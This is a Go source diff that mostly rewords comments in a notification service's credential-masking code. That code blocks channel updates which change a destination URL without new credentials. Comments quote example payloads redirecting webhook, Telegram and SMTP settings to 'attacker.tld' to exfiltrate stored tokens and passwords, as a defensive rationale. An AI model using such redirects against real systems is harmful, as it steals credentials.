@@ -6,21 +6,21 @@ import (
 	"strings"
 )
 
-// MaskedPrefix is the sentinel prefix for masked values. When the API echoes credentials, real values are replaced
-// with strings starting with this prefix; when the update endpoint receives a value with this prefix, it treats it as "keep the existing database value unchanged".
+// MaskedPrefix is the marker prefix for masked values. When the API echoes credentials it replaces the real content
+// with a value carrying this prefix; update endpoints that receive a value with this prefix treat it as "keep the original value unchanged".
 //
-// Using a prefix rather than an empty string or a fixed constant allows us to attach a small identifying hint
-// (see MaskedValue) so operators can tell which bot is which without re-pasting the secret.
+// Using a prefix instead of an empty string or a fixed constant allows attaching a small recognizable hint
+// (see MaskedValue) so users can tell "which bot this is" without re-pasting the key.
 const MaskedPrefix = "__masked__"
 
-// MaskedValue generates a masked representation of a secret:
+// MaskedValue generates a masked value:
 //
-//	"__masked__"              original value is too short; no hint given
-//	"__masked__:…ab12cd"      includes the last 6 characters of the original value as an identifying hint
+//	"__masked__"              the original value is too short to provide any hint
+//	"__masked__:…ab12cd"      includes the last 6 characters of the original value as a hint
 //
-// Exposing only the last 6 characters is deliberate: the distinguishing part of a Webhook URL lies at the tail
-// (such as a WeCom key or Feishu bot ID), whereas the prefix is identical across bots and offers no identification value.
-// Six trailing characters are not enough to reconstruct the credential, but enough for the operator to recognize which group it belongs to.
+// Exposing only the last 6 characters is deliberate: the identifying information in Webhook URLs is often at the end
+// (such as a WeCom key or Feishu bot id), while the prefix is the same across bots and carries no identifying value.
+// The last 6 characters are not enough to recover the credential, but enough for the operator to recognize "this is that channel".
 func MaskedValue(secret string) string {
 	if len(secret) <= 6 {
 		return MaskedPrefix
@@ -28,14 +28,14 @@ func MaskedValue(secret string) string {
 	return MaskedPrefix + ":…" + secret[len(secret)-6:]
 }
 
-// IsMasked reports whether a value is a masked sentinel (i.e., echoed by the API and left unmodified).
+// IsMasked reports whether a value is masked (i.e. not modified after being echoed by the API).
 func IsMasked(v string) bool { return strings.HasPrefix(v, MaskedPrefix) }
 
-// MaskConfig returns a copy of cfg with the channel's credential fields replaced by masked values.
+// MaskConfig returns a copy of the configuration with credential fields for the channel replaced by masked values.
 //
-// Returns an empty map rather than the raw config when the channel kind is unknown—it is far safer for the UI to show
-// an empty configuration than to dump potentially credential-bearing raw data when a channel kind is unrecognized.
-// Non-credential fields are preserved as-is so the UI can display them normally.
+// Unknown channel types return an empty map instead of the original config—better for the UI to show "configuration unavailable"
+// than to echo the entire original content (which may contain credentials) when the channel type is unrecognized.
+// Non-credential fields are preserved so the UI can display them normally.
 func MaskConfig(kind string, cfg map[string]any) map[string]any {
 	channel, ok := Get(kind)
 	if !ok {
@@ -51,8 +51,8 @@ func MaskConfig(kind string, cfg map[string]any) map[string]any {
 			out[k] = v
 			continue
 		}
-		// Nested structures like headers are treated as a single credential unit: checking individual sub-keys would require
-		// each channel to declare another set of rules for which sub-keys are secrets, adding complexity far beyond the benefit.
+		// Nested structures like headers are treated as a single credential: declaring per-subkey credential rules
+		// for each channel would add complexity far beyond the benefit.
 		if s, ok := v.(string); ok {
 			out[k] = MaskedValue(s)
 			continue
@@ -62,63 +62,62 @@ func MaskConfig(kind string, cfg map[string]any) map[string]any {
 	return out
 }
 
-// ErrDestinationChangedWithoutCredentials indicates that "the destination address changed, but the caller did not explicitly
-// provide values for the credential fields". Returning this error instead of silently allowing the update or silently dropping credentials
-// is explained in PrepareConfigUpdate.
+// ErrDestinationChangedWithoutCredentials indicates "the destination address changed, but the caller did not
+// explicitly state the credential fields". It is returned instead of silently allowing or silently dropping credentials;
+// see PrepareConfigUpdate for rationale.
 type ErrDestinationChangedWithoutCredentials struct {
-	Changed []string // Destination keys that changed
-	Missing []string // Credential keys not explicitly provided
+	Changed []string // destination keys that changed
+	Missing []string // credential keys not explicitly stated
 }
 
 func (e *ErrDestinationChangedWithoutCredentials) Error() string {
 	return "destination address (" + strings.Join(e.Changed, ", ") + ") has changed; please also re-enter credential fields (" +
-		strings.Join(e.Missing, ", ") + "): provide a new value, or explicitly leave empty if credentials are no longer needed. " +
-		"Existing credentials are only valid for the old address; keeping them would send them to the new address."
+		strings.Join(e.Missing, ", ") + "): provide new values, or explicitly leave empty to indicate no credential is needed. " +
+		"The original credentials are valid only for the old address; keeping them would send them to the new address."
 }
 
-// PrepareConfigUpdate merges channel configuration while guarding against the security-sensitive "destination address change" scenario.
+// PrepareConfigUpdate merges channel configuration and handles the security-sensitive case of "destination address changed".
 //
-// It replaces bare MergeConfig on the channel update path to close a practical exfiltration vector:
-// destination addresses (where messages go) and credentials (what identity is used) are separate fields, and MergeConfig
-// preserves existing database values for any unmentioned or masked keys. Without this check, anyone who can PATCH a channel
-// could **change only the destination address while leaving credentials untouched**, tricking the server into sending real credentials
-// from the database to an attacker-controlled endpoint:
+// It replaces bare MergeConfig on channel update paths and addresses this practically exploitable path:
+// destination (where messages go) and credentials (what identity is used) are independent fields, and MergeConfig
+// preserves original values for any key not mentioned. So anyone who can PATCH a channel can change **only the address
+// and say nothing about credentials**, causing the server to send stored real credentials to an attacker-controlled endpoint:
 //
-//	webhook  {config:{url:"https://attacker.tld"}}      → original Authorization header sent to new URL
-//	telegram {config:{base_url:"https://attacker.tld"}} → /bot<real-token>/sendMessage sent to attacker
-//	email    {config:{host:"smtp.attacker.tld"}}        → username and password handed over after STARTTLS
+//	webhook  {config:{url:"https://attacker.tld"}}  → original Authorization header sent with the request
+//	telegram {config:{base_url:"https://attacker.tld"}} → /bot<realToken>/sendMessage
+//	email    {config:{host:"smtp.attacker.tld"}}    → username and password handed over after STARTTLS
 //
-// This vector is completely silent, does not rely on HTTP redirects (so blocking cross-host redirects cannot stop it),
-// and directly defeats the goal of configuration masking ("never echo credentials back to the browser").
+// This path is completely silent, does not rely on redirects (so rejecting cross-host redirects does not stop it),
+// and directly defeats this package's masking goal—"credentials are not echoed to the browser".
 //
-// Rule: whenever any destination key is changed to a new value, the caller must explicitly state the intent for **every** credential key:
-//   - Provide a new value → use the new value
-//   - Explicitly pass an empty string → credentials no longer needed for this field (preserves clear semantics)
-//   - Echo back a masked value / omit the key entirely → reject
+// Rule: whenever any destination key is changed to a new value, the caller must explicitly state **every** credential key:
+//   - provide a new value → use the new value
+//   - explicitly pass an empty string → the field no longer needs a credential (preserve clearing semantics)
+//   - pass the masked value back as-is / omit the key entirely → reject
 //
-// The third case is rejected because a masked value specifically means "keep using the old credential", whereas the old credential
-// was only authorized for the old destination. We intentionally do not "silently drop credentials"—for optional credential fields
-// (webhook headers, email password), that would silently strip authentication while returning HTTP 200, which is much harder to debug than an explicit error.
+// The third case is also rejected because a "masked value" means "keep the old credential", but old credentials
+// are valid only for the old address. This deliberately does not "auto-drop credentials"—for optional credential fields
+// (webhook headers, email password) that would silently become "no auth but API returns 200", which is harder to diagnose than an error.
 func PrepareConfigUpdate(kind string, stored, incoming map[string]any) (map[string]any, error) {
 	channel, ok := Get(kind)
 	if !ok {
-		return nil, fmt.Errorf("channel kind %q is not registered", kind)
+		return nil, fmt.Errorf("channel type %q is not registered", kind)
 	}
 	secrets := channel.SecretKeys()
 	destinations := channel.DestinationKeys()
 
-	// If a non-string credential value (such as the webhook headers object) contains a masked sentinel literal inside it,
-	// the caller has embedded a "keep existing value" sentinel inside a nested structure. MergeConfig only recognizes top-level strings
-	// with the prefix as masked values, so a nested sentinel would be stored verbatim in the database—persisting the literal
-	// "__masked__" and silently breaking authentication without any error. Reject it upfront.
+	// If a non-string credential value (e.g. webhook headers as an object) contains a masked literal,
+	// the caller has embedded the "keep original" sentinel inside a structure. MergeConfig only treats
+	// "string with prefix" as masked, so this form would be stored as-is as a plain object—literally writing
+	// "__masked__" into storage, silently breaking auth with no error. Reject it.
 	//
-	// This check must run **at the very beginning**: when the destination address has not changed, the function returns early below,
-	// so placing this check later would only cover the destination-changed branch.
+	// This check must come **first**: when the address is unchanged the function returns early, so placing it
+	// later would only cover the "address changed" path.
 	if err := rejectMaskedInContainers(incoming, secrets); err != nil {
 		return nil, err
 	}
 
-	// Identify destination keys that actually changed. A masked value means "unchanged".
+	// Find destination keys that actually changed. A masked value means "unchanged".
 	var changed []string
 	for _, key := range destinations {
 		raw, present := incoming[key]
@@ -134,11 +133,11 @@ func PrepareConfigUpdate(kind string, stored, incoming map[string]any) (map[stri
 		}
 	}
 	if len(changed) == 0 {
-		// Destination unchanged: perform a normal merge (masked values keep stored values, empty strings delete keys, others overwrite).
+		// Address unchanged: normal merge (masked values keep original, empty strings clear, others overwrite).
 		return MergeConfig(stored, incoming), nil
 	}
 
-	// Destination changed: require explicit values for every credential key.
+	// Address changed: require explicit statement for every credential key.
 	var missing []string
 	for _, key := range secrets {
 		raw, present := incoming[key]
@@ -156,11 +155,11 @@ func PrepareConfigUpdate(kind string, stored, incoming map[string]any) (map[stri
 	return MergeConfig(stored, incoming), nil
 }
 
-// rejectMaskedInContainers rejects submissions that embed the masked sentinel inside non-string structures.
+// rejectMaskedInContainers rejects submitting a mask sentinel embedded inside a non-string structure.
 //
-// The masking mechanism assumes the entire field value is a string. Object fields like webhook headers
-// can only be masked as a whole (as the string "__masked__") or submitted as a whole; embedding the sentinel inside the object
-// cannot express "keep individual sub-key unchanged" and would instead be persisted as a literal string.
+// The masking mechanism assumes "the entire value is a string". For object fields like webhook headers,
+// the only valid choices are to mask the whole field (as string "__masked__") or submit the whole field;
+// embedding the sentinel inside an object cannot express "keep unchanged" and would be stored as a real value.
 func rejectMaskedInContainers(incoming map[string]any, secretKeys []string) error {
 	for _, key := range secretKeys {
 		raw, present := incoming[key]
@@ -175,26 +174,26 @@ func rejectMaskedInContainers(incoming map[string]any, secretKeys []string) erro
 			continue
 		}
 		if strings.Contains(string(encoded), MaskedPrefix) {
-			return fmt.Errorf("field %s contains masked sentinel %q inside a nested structure: this field must either be left masked as a whole to keep existing values or submitted with complete new values",
+			return fmt.Errorf("field %s contains mask marker %q: this field can only be left empty as a whole to keep the original value, or submitted as a whole with a new value; a mask placeholder cannot be embedded inside a structure",
 				key, MaskedPrefix)
 		}
 	}
 	return nil
 }
 
-// sameConfigValue compares whether two configuration values are equivalent. Comparing via JSON serialization handles
-// numeric type differences—e.g. a port submitted by the frontend may be an int in Go tests while the database value unmarshals as float64,
-// where direct `==` comparison would falsely report a change.
+// sameConfigValue compares two config values for equivalence. JSON serialization is used to handle type differences—
+// for example the frontend submits a port as a number while storage returns float64, so direct == would misjudge.
 //
-// "Blank" values must be normalized before comparison: an empty string and a missing key represent the exact same state in this config model,
-// because MergeConfig treats an empty string as an explicit clear and deletes the key. Without normalization, an optional destination field
-// left blank (Telegram's base_url is the prime example: leaving it blank uses the official API endpoint) would hit this failure sequence:
+// "Empty" values must be normalized before comparison: an empty string and "key absent" represent the same state in this
+// config model because MergeConfig treats an empty string as an explicit clear and deletes the key. Without normalization,
+// an optional destination field that stays empty (Telegram base_url is the only such field: empty means use the official
+// address) would follow this path:
 //
-//	Created with base_url:""  →  first save deletes the key via MergeConfig
-//	→ second save receives incoming "" while stored lacks the key, judged as "destination changed"
-//	→ credential is still the masked value → HTTP 400 "destination address has changed, please re-enter credential fields"
+//	created with base_url:""  →  first save deleted by MergeConfig
+//	→ second save: incoming is "", stored key missing, treated as "address changed"
+//	→ credential is masked → 400 "destination address has changed, please re-enter credential fields"
 //
-// Every subsequent save would fail unless the user re-pasted the Bot Token, even though nothing was changed.
+// After that every save would fail unless the user re-pasted the Bot Token despite changing nothing.
 func sameConfigValue(a, b any) bool {
 	if isBlankConfigValue(a) && isBlankConfigValue(b) {
 		return true
@@ -207,9 +206,9 @@ func sameConfigValue(a, b any) bool {
 	return string(ra) == string(rb)
 }
 
-// isBlankConfigValue reports whether a configuration value is considered "blank".
-// Its definition must match MergeConfig's clear condition (strings.TrimSpace(s) == ""),
-// otherwise a gap would arise where MergeConfig deletes a key that sameConfigValue considers non-empty.
+// isBlankConfigValue reports whether a config value is "empty".
+// The definition must stay consistent with MergeConfig's clearing rule (strings.TrimSpace(s) == ""),
+// otherwise a gap appears where MergeConfig thinks it should delete but sameConfigValue thinks there is a value.
 func isBlankConfigValue(v any) bool {
 	if v == nil {
 		return true
@@ -218,16 +217,17 @@ func isBlankConfigValue(v any) bool {
 	return ok && strings.TrimSpace(s) == ""
 }
 
-// MergeConfig merges incoming on top of stored when updating channel configuration.
+// MergeConfig merges incoming on top of stored for updating channel configuration.
 //
 // Rules:
-//   - Keys in incoming with a masked value → preserve the original value in stored (user did not modify this field)
-//   - Keys in incoming with an empty string → treat as explicit clear and delete the key
-//   - All other keys in incoming → overwrite with incoming's value
-//   - Keys present in stored but omitted from incoming → preserve (partial update semantics)
+//   - a masked value in incoming → keep the original value from stored (user did not change this field)
+//   - an empty string in incoming → treat as explicit clear, delete the key
+//   - other keys → overwrite with the incoming value
+//   - keys present in stored but absent in incoming → keep them (partial update semantics)
 //
-// Why an empty string means "clear": when a user wants to remove a previously configured optional field (such as a signing secret),
-// submitting an empty field in the web form is the natural way to express that.
+// Whether an empty string means "clear" must be explicit: frontend forms submit unfilled fields as empty strings,
+// and treating them as valid values would actually clear fields meant to "keep original by leaving empty".
+// Explicit clearing is chosen here because there is no other way for users to clear a mistakenly set field.
 func MergeConfig(stored, incoming map[string]any) map[string]any {
 	out := make(map[string]any, len(stored)+len(incoming))
 	for k, v := range stored {
@@ -236,7 +236,7 @@ func MergeConfig(stored, incoming map[string]any) map[string]any {
 	for k, v := range incoming {
 		if s, ok := v.(string); ok {
 			if IsMasked(s) {
-				continue // Masked value = unmodified, keep stored
+				continue // masked value = unchanged, keep stored
 			}
 			if strings.TrimSpace(s) == "" {
 				delete(out, k)
